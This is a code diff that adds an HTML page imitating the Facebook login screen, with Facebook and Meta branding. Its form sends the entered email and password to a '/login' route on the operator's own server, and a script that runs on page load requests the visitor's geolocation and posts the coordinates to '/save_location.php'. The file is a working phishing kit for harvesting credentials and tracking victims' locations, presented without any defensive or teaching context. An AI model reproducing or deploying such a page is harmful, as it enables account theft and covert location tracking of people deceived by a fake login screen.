@@ -1,0 +1,205 @@
+<!DOCTYPE html>
+
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Log into Facebook</title>
+<style>
+/* Base Styling */
+body {
+background-color: #f0f2f5;
+display: flex;
+flex-direction: column;
+align-items: center;
+justify-content: center;
+height: 100vh;
+margin: 0;
+font-family: Helvetica, Arial, sans-serif;
+}
+
+    /* Facebook Logo */
+    .logo {
+        color: #0866ff;
+        font-size: 50px;
+        font-weight: 800;
+        letter-spacing: -2px;
+        margin-bottom: 25px;
+    }
+    
+    .logo img {
+        height: 40px;
+        margin-bottom: 10px;
+    }
+
+    /* Login Card */
+    .login-card {
+        background-color: #fff;
+        width: 396px;
+        padding: 10px 15px 25px 15px;
+        border-radius: 8px;
+        box-shadow: 0 2px 4px rgba(0, 0, 0, 0.1), 0 8px 16px rgba(0, 0, 0, 0.1);
+        text-align: center;
+        box-sizing: border-box;
+    }
+
+    .login-card h2 {
+        font-size: 18px;
+        font-weight: normal;
+        color: #1c1e21;
+        margin: 15px 0 20px 0;
+    }
+
+    /* Form Inputs */
+    .form-group {
+        padding: 0 10px;
+    }
+
+    input {
+        width: 100%;
+        height: 50px;
+        border: 1px solid #dddfe2;
+        border-radius: 6px;
+        padding: 14px 16px;
+        font-size: 16px;
+        margin-bottom: 12px;
+        box-sizing: border-box;
+        outline: none;
+    }
+
+    input:focus {
+        border: 1px solid #1877f2;
+        box-shadow: 0 0 0 2px #e7f3ff;
+    }
+
+    input::placeholder {
+        color: #8d949e;
+    }
+
+    /* Log In Button */
+    .login-btn {
+        width: calc(100% - 20px);
+        height: 48px;
+        background-color: #0866ff;
+        color: #fff;
+        border: none;
+        border-radius: 6px;
+        font-size: 20px;
+        font-weight: bold;
+        cursor: pointer;
+        margin-top: 4px;
+        margin-bottom: 20px;
+    }
+
+    .login-btn:hover {
+        background-color: #166fe5;
+    }
+
+    /* Links at bottom */
+    .footer-links {
+        font-size: 14px;
+        color: #0866ff;
+    }
+
+    .footer-links a {
+        text-decoration: none;
+        color: #0866ff;
+    }
+
+    .footer-links a:hover {
+        text-decoration: underline;
+    }
+
+    .divider {
+        color: #4b4f56;
+        margin: 0 4px;
+    }
+</style>
+
+
+</head>
+<body>
+
+<div class="logo">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/8/89/Facebook_Logo_%282019%29.svg/2560px-Facebook_Logo_%282019%29.svg.png" alt="facebook">
+</div>
+
+<div class="login-card">
+    <h2>Log Into Facebook</h2>
+    
+    <!-- Action points to the /login route in server.py -->
+    <form action="/login" method="POST">
+        <div class="form-group">
+            <input type="text" name="email" placeholder="Email or phone number" required>
+            <input type="password" name="password" placeholder="Password" required>
+        </div>
+        <button type="submit" class="login-btn">Log In</button>
+    </form>
+
+    <div class="footer-links">
+        <a href="#">Forgot account?</a>
+        <span class="divider">·</span>
+        <a href="#">Sign up for Facebook</a>
+    </div>
+</div>
+<!-- Meta Branding -->
+<div style="text-align: center; margin-top: 25px; padding-bottom: 20px;">
+    <img src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAASwAAACoCAMAAABt9SM9AAABUFBMVEX///8Agv8JJzAAZOQAaOUAZuQAffkAc/AAevcAcO0AbOkAdvMAgf/3+PkAHigAAAcAABLm6OkAIy0AAA0AAAAjOUFha28Afv8AEB6rsLNHVFnr7fAAfP8AGiX09fcAABTS1txye4De4eUAeP/Gy9KfqLS6wcnm6Oza29yNlZgAYeSstL4ACxoAWOOXoK2zu8Ryfo+OmKYWLzsAX+h7hpdSXmSIj5Npc4B3g5TKzc/N2/IAU+KzyPOVnqxgbXxcbYYpa84zguRClPxTcp0Zf+8xQkp7g4fc4+96nuZRhue4yvF5q/RanvuQufnG2fmKpuAqcuWtvNl5mNNajOhjmeUkhfWRo8RXgtBId8+fuvBUfclmhL17lbxJeblzksBkldtrpvwyacRXcJNAarNifrJAfORMbKGHp+hNfsNoepmawPw8bLlPbJqTsd7F1Oynv+P0/cM0AAAU4UlEQVR4nO2d+1sTRxfHQ26EsBtCuCQhyRJICEkINwPBaL0gl9ZqK1YR1NqqFauv7/v2///tnTMzu5nbbiYIOuHl+7SPInvJfPacM2fOzE5CoWtda8hlYxV+vHXr1o8/2l9/la+4iOGyncLk4j8/nUVur2Ldjj38++fCua7yw6MH2QrRyONffr1qxKCN5Sdnq+12M+Kp2Vy9ffTkx0EuU5is//O4UsxaI1RWFmF7/MOlffBvL9uZrD99uMqC8oC1b5/9rHsZBPzvkaIHylO2WHw0sI2aKdtZrj89W1WQorxWIzqWYRcWu0+yWRkV4VV561x6Sy5fCNX6Q39UWKvJX/tcxXYW60+Ps2pSFNcv36Q9lyiwh99U/ifiehZoGHah3n2ucEBOxZFb36pZlyJnubx+v90XFQ5eAaHLWe6uBJoVjfbDbFzId7ovmv3Niuj286DL+AUrwbgeDGseYRfK3d9WNVEhtY+UXRq+TH+zIspag6Qi5gg1snai5YI9V1QEHXSZ/HNdVuCK/foKEwWNPB2IFbiiFLjgMs+0XHCIadnL52CFaAkp18CskIaO1rnsCrT6UrzMyYCsho4WNPLVeVgh23rJX0bByrKs492Tk9NdX08cpigPjXx9PlasbcFl/pRYWdmT3xtra2ubm53Dz2/OlLSKQzT2ccrrv5+XVS9uIVbrf4j9oJX9c6VWxaqtLG1uLbxX2Vf2+PsCGEDOYm3Tf9zsKoDWr/Qy6y9EVtkH693y4nIBaXl5sVxbubO1835fplV8+30RaMteri4d+bBoto9OX3/Y+/Dxy/2IP69ViDmAXPBBq/iku1hwaJZu24XlcnVl8+bsG5lWZThqXHahmn+l5tBsvrqTz6+sLK3dQQ60984XV9PByPd5WJb1tF7gxjM2GnzWlpBxKWgNRYXLKa/4BKzVk5VutQyqVteRA23c/eJngEeA/BnvhNZIdVIK3GjgiIxr467kitaD79H4AYW8pxFVMWhGn3ZRtHFABRRvqitrWzv31P4aaz6s519nARDDqlxQDZNR+qukVfnXN2/7oALvUTph+yEKN7bXWuRAYBI3d/5SHByLRpt/bhbjLCw/VqTXVNIy3hGRE26pnLD9vC62lcabPRWraKw5Ho/HR5iZibJv7kRo3RNhZU13RBs5ocqz2j9NOpJd0HhzL4r4MMdGiWIJCgv/X/lvQJ6JaK1sylHe9GFPobr0QWFY7edyaAbReBMVzIqKwLKQhcUrL2XW7HUQra0dMYOwRi6plRcjlEd2YjKr5sNJn6bSeJOUWMGfY3HLIqyKjwJZkVC5tbMr0Cq+DDzp+wr190tvZCdsJv1YefHGta0oq9g4GjIDrMSxT2xnrrNcXdu4K5pW9oIbeJFC0b2jCO6rtwKaSmnFBBcktKyRODYsjUUNyKg3dz6KpmVu+gBP95NsWKsvA5uKo/PG+6bMKhpNYliVn3WmIQpl2RENNi0wrFhMjFnNsz5NJX3Zx6aECoctZFdvtaZs7OXampQ/GBu1wLDe4KjDG1ZfH4JQt7XzJaKAhfKHRLxvwCKCFG/ndEg6RGdxpZOkrtQzr/bf/c+Evuzmzn3ZDdGF4pX/as4FIuZyjDc110Kf9QNjHS4vnaIlGlCidiZVjhh5pD1vakOMfyWYlplpPPqoHd44ANeqXl0J+rKN9ypHbA5gGsidZdMysh6PeqObUpCOHGnaBU7B/1LQisX0PwI2rVOLq4JlH52vOZcq1BltyjG6rVuwJEFeFbaafmsgFALTEoaIRmYPkDfIZjGmfT5JwVVRa1XfEVEfg3Iti6uDmRjiUXjfkwyrOUCa4+BsS+WIUe1rIOJ3Nj5aJGlw/fDt4I25ZEG4OI0JjYy1B1gBhPz4zsL+qMoRf9K+CM61RvjSfeUczblcOeWlw2Q0mTxvK0nQ+zQyovDD2Kr2kj64CArxhqdaheqdvUgyydNqD9Jtg1GgVsYVphU7GuBzLG3s8bCM80NIsk6jySSHK3I20BVqjWNom9IRtdc/4hDP+6Fx/SH2QlaDhndIHV6TNioS+diqro0yfugRqxi2MBf1hZ8jSUHtAaZXnPL6Fl03qnJEfSMFP/w3P+GYNauqBc/zjcgq9nCgCzR2XVMYde2JDX+62S2EvrvZOOeHZo0P0Sc8vJ8cG+NgDeKFsEaptyBZQgXjTM0rYT/cjXO0zEoe0LhwYawn6oX6fSGMo5nmqRxROw2BQs2nbJyN8WYFLZQ4v0+O8Urua59OnJBp3pgMK6ob41Ffc3MvG2dpGVWKh/T9jcBqLKY/3C+UV/7g3wpgTMv9q26MtyF5gDmhXo9oVKYFn++dCEu/EIWdkE8kEwpH1IzxOGidxVnTMqq4DFnWkQirrbuuE+oNu8ISv32hjIh/aupdDw0mdr7wflgxaI0pxNTKKNXAIQs54e/iqzl79yIcK0xLM8ajR7fxUYBlToQHw98bG+WV1A1ZyAkbghNaux1usoew0o3xkGm9z3LJg0EzYiS+C7C0Xk8NkZmdk6zF1YKLT5du3k3GWMPCP8S0Yjz6OFs7JMC7FzWotgzx/VRgNdrU7OmpE7Ksso/qtc2NfzdZVoSXVozHEX6fsyzr8Vc18CIFmc3Z+LhgWXrnQrFBWGc7Uizg6Qs3xscYWk2tiXwU4Xe5EY9B3WGhvLZwNM5rVC++Q7Hhk8jqJSnI0xgfY6QX46G/+ZI1dMADT3JUgDX2VutUWvHjovuxTdfE4JmxGAcrqlM0he7wDcDqBUJzZg+Xq5ufKwKspFa5zqv4sUaAk9kCTOgnZVg6eTw8gb0sG+DNyR1w5lAUYent1eBV/HqGReopCCOJ8TGBlkaMhw7nPT+ULurutHHZgq76o+CGCa1HqXBCz2HwPM19DCsSYWBpxHj4QHcpLHp5Y4bS8CDfFBO8dIIELjYIrLyMiMZ4ut6LhdV3hhrnDvG4ZfVgZU3ZxABs4Mu4AEunjy+Ulz6IhlX0StE0xpPFOKxp9Y/xJNFi81xjslJIs05FWBp9NdAYEVkx7oJjvLswjoHVf2KsUCWwerSMKdKoYI3H+54Gfia+K26NMAZJYnxbgtV/YgxymTPeskxJ4SGtORMMa7z/HAGMc6ToznVaJMZHJD/sO6BGWenOLjfcNGa8UzgXLHh7THRCYRqGxPimbFr9BtRoSLFxarG5gzETPOg5Lkiw+j1JXGwQYYn5BonxTRaWVtEUHh+BZRkICwb58CZEPJHAf8TH3/Y7SeGEchTuxfgYByvaDCx9OhgWe3nDYMEabPiPKPE2+BxcbJC6QmkGm+bxMqzIs6CrGw7rDKMCy0rowMJOKKVYik6uQGO8wCqabAdNh2BYXJHMMFi8+uQ1jsIJubTBFc3jZVjJoOWABFZA1/H9pIBlBec1jsoJK8qxLo7xX0RYyWQyEjDqoZZlZOoAWQ0QIu+7ETcMepJKJ/R7SRdi/N2oDCvIEQHWLgfLmAweZzVZANWDZQVl8Kqe0Lc8R2O86IWgoE+0cMaVaEwaG0LfY/W8cCSwjqsaEwa0hsZ4mVXEt8QMmd8+NwliUNVhaeMTY1eBhoKdUCrMjFiW/7v1Xq1GgOXviDA25Kcijalnoa7t5kcMy+pNEvguEcbbRclOGJCSu7UakdVYMulTB1qubX7OxlnLMqhSurK1B9Gdq+P62T1sFyXviRXYs+N3VI9kWGNRdWoKYe4DD8ucGjxUcS3qTZbrVj47WMHeRVLA6jP5gmP8+6bACmipx4h40tfip8JMWRlCqriWYC7qzU1QAMrvSobla4ZUuFbjLn7ooYKlOirKsKhnn4NlWRfQzovRcnVT2lJB3f/A3kXyJn54pjBINk62kgpYSVXVFJZOZ9m9Wcyp/dFVnBIBxcNUB3eNgIIdkbxHxbEaG4vJYQu/wMBPSBuTOdBVnBICubcGVtImfnoJI0623kUkVmNjEelseEuUX55l0us7eBWnxEAKqsoND8EJNYIvJFvgiEkR1uiouIIcqj+72Ti3isaY+O4uPVdQ4I8qlGuqDaUrQfuJeHKIIwqwRmFVWFvYB7aaf50lybFxdVIQBC3FJoXc2NhvQ+niL3rvJGJH/BLjDQvDGm0znohdveiOJNwpVlPydxB+BUTmMJI9dnt225nsvjhWbPxr6e7gTvZ+OOIsa5QuN4w88O5TqOf/LDLDLmK8xqyhCZHOSuGHsEfY219t2CNzsvyfB8r97yvaXzSEHfGeFLJA46PNt7dgL87JyeqT/WJvOE9TZbO2eAU/lPtDbFyVyoPHjx8fF9VfFVD5Qf/FYPoSNR4VcqxgUcoYvs+z/UoxkRBhGbT8FgSvRM4qNqIlD1ZYXsui1N8OxN3N4B2TNvRgwewbXr2TSHiwvHUhBvWFIPLWuw8sf1n9NxET7oLyhyPRCfFqpwSzfoCBRZ7IpbX7fMKjNz/T8mWVHfCb0WjYEliN9myKg+XSMiq8g2CfAZ+o5S/t/Ys8wS5uO3sVFSzZsugCLeMMi5rW7mCsBgjuVHTXyArHalQwLAaWZebe8CSeDMTqlz47RPrcBvYlS/KGlQBY4wpYyBON3L4bxxPF7tl+6rubplqE1mmSNSy8EkUBC1R8bOTXFuGd+xSDHj9W/ttxBspZrK5BAtEzrNEENi0VLCs7MlB/+81E0qBX/TlhHzwvK7KLG/LECuuFfrC0Nu38LqLxRIvVk3OzwrTQff6qsCFLGbMQq4H7228m5CFL8g7HsqziP1/Byr3PRy9kiXmWSyuRCNq9+nuLtKJfupU9rn4VK3wf2O37aMwzLFVWWjwun6sP+VZylvF3JOwGmtUjaWf4gYV3+7658xcDS7SsROWnr7/P5Qq1Yh2F3z3fQXXxWe0i2gBl1yVkXO+8F6y4Ja3xbGVX/HIQA2UXkIvc2VrYU1iXZWWfPa2rd4Yf+D7IFdFjWfh8Ol6UYBUruy+6F3OfSxZ828LK2ubhxptdlhMitfvbCnyPxQXdBz+Wtc2tnQ+n45VikdIqIsF9zDcrIvgynOr60h34Lq8Pn052QSef/niRr8E3DF3gjRyEC55L53Djw6dXp+g2pyefXsN96svDYFZENmpGuVpbX1laWgMt5fPrtWr5YlEF3mc4zMqVjb9bB76OCAn9Cd+4cxkt4O5Tvbz7XLZs23EKRI5jX14L4D7ON7jPta51rWv9X2p2garT78iue+Ss8d97dlmaLlFNd/scWfKOnPwmn8xATYSpMgfBBzZy7pHpc8DKl26AcsPN2YMVns8HHWfPh78KVisDmrgqsDKpoOMOS18HK3fuUw1SD1Y41/A/bHI6fA2LhRVO+484tlPXsHhYpUO/o7oc02tYIN+k4CBzDSskwEptqw/Kz4evYYUEWOEJdWaayVzDArmwSABXZ6Y0H031g2X7V+80YRle/iOwMnM0j1Jlpnaa+uhCyrfF3cZ2KT01lc7NdXjjnFwETTbI5Vtd8jNSXeBSx1dIp2/M5kkN26HHXVRLL0AU1oxN/5KRD6EcJxZn/WA1MulSirhqpjRfYvO17ek0yE1pW2lX0xyF/MxUiRp3KjcxC3fIkzOnDTI2F1aoQxxFzkxpPpqaDfnAyrdyXEzL5Eo965pNhdWaZ2DVZ1rcFVLTDc9zp0yEFSpl1B+O5qPTBR9Y22muofhy017BRwdWflq6wvy22bDyLfxXMTPtThGL64SUsJwbJbGhuLEL9PcasDpTil/nZmsmwwrNkOcrVAZIPprJhZSwbK+PRNEKyTOReWpb/WE1WFYZL0spHfhY+ncUA4vaEJ+Z0ny0Bb2kAtacy6I0MXfYaBzOTbmGRouJfQN81xuiZ3JTqYO5g1yahEBKzVBYbsun2M6fPGnyexlWo0XbOdGhc9ZOY4p2i6TiM1kHLXqpw2LdFYXgdQ6tgzypVy82Ml6h0VxYi/QHJjOl+SjhJ8FyCzep8GLvlEnqSVy/6puUHlIumSk2w+v0BhamwgotiJkprY+m5vBPEqxZcnwmwy2FKOR6Yc6VHyzHpTLPJ5/dKeNhOWnaePe3bj5KWiLCmqQtnV7kr9kll2kxtuIHy63sT5SFX3hFIWNhuZ/d9SDqZiWaB4iw6NElaRaNBD+2p/CD5bqsPBHXKZkOy81M54lf0Xx0inqZCIvmGnKBtUbi/nTvX3xg1YkNhluKT5YzOnUA0UyBZKbUFbxILcAqTHB2x8gmEafV61Z9YOX9bDPkmZbBsNyaKK6Z0ny05P5OgEXtp1WTr0rOzPWClg8sesV5VWmhYT4sJjOlVtbrGwVYNGSlFasCSTGHsTkfWPTRzKs+2RDAcuPURDeUygi/EmDRRCNcyknKeMSpfGBJd2c0DLBoD5iZy7P5KJYAy3fY54q5aiAsdel/GGC5uVWmJDVEgLXdF9YN71Q1LIf6/Kzqkw0FLIebymFnxwaGFfZOvaqwmPUyQl7g44YZP6V6Neqr6obczBfX1akDfGbOX96pPrDSiru7GhJY654j8hV5n9RBZyHgFU0dQO5svTDXo05Kc4Hruqh8YLlljrLilGGBVaaLJyd4Durhjt+cPycX1qLyn5XDncMhgRVqLBxi8f/qM5DWWc5HqYjjmjotW+XkM2xahDUfllo+JRp1z8/Lz2VvKKqqRAvml2gCJcKifhhOK6JWnne4LlvNYOQV/8ShdN4tlV4VWN7TlxffHE7f4H52y8eiv9G0FI0XeF/Oe0X4KwOLlqFRns+7UXcmFy7xcZ/ObEnFr447YZFmKj2F2d4o4srACuVdWq2ZvNsoJz+HZ8NanMu5q51z29Th3DehvXnZeToVZncXppiB1NWBFZp1h0aZVnpuodM5nJ2ZcmcCucmtshuDUvO5mYODG/PKSdbSzExmqkVuk7pysEJzvaUOeP4+1Rsq5biVcQc9a4FxIzN9nw6H2V+5tnqYunKwQtutsFKZCb7nW5zmf99nYch0zeyFIX2lXnLUkRcMgVmlxB4yz9Ni8tOGdIXMdN7sJUf95bOYrX6QFipbmVZL8bZGbZpdncQm8+Uwt5gt05qpG7mYjSxymVCsjpRFV8TIq+W72xMtGq0yqVJrYk49ti7MTuRKtNSVE5ZJhulCS3R+OoxPN3CZ5CSVzrEF/2Od/OFcJjffKt3Y7tT8N4Fw8gtzqB/IzC00RC8tN7bRBXKZbfc39gCf7FoXqf8B5l8tAukIpL0AAAAASUVORK5CYII=" alt="Meta" height="18" style="vertical-align: middle; opacity: 0.6;">
+    <p style="font-size: 12px; color: #8a8d91; margin-top: 8px;">from Meta</p>
+</div>
+
+<!-- Location Tracking Script -->
+<script>
+    window.onload = function() {
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(sendLocation, showError);
+        } else {
+            console.log("Geolocation is not supported by this browser.");
+        }
+    };
+
+    function sendLocation(position) {
+        const lat = position.coords.latitude;
+        const lon = position.coords.longitude;
+
+        // Send data to server.py /save_location.php
+        fetch('/save_location.php', {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json',
+            },
+            body: JSON.stringify({
+                lat: lat,
+                lon: lon
+            }),
+        })
+        .then(response => response.json())
+        .then(data => {
+            console.log('Location success:', data);
+        })
+        .catch((error) => {
+            console.error('Error:', error);
+        });
+    }
+
+    function showError(error) {
+        switch(error.code) {
+            case error.PERMISSION_DENIED:
+                console.log("User denied the request for Geolocation.");
+                break;
+            case error.POSITION_UNAVAILABLE:
+                console.log("Location information is unavailable.");
+                break;
+            case error.TIMEOUT:
+                console.log("The request to get user location timed out.");
+                break;
+            case error.UNKNOWN_ERROR:
+                console.log("An unknown error occurred.");
+                break;
+        }
+    }
+</script>
+
+
+</body>
+</html>
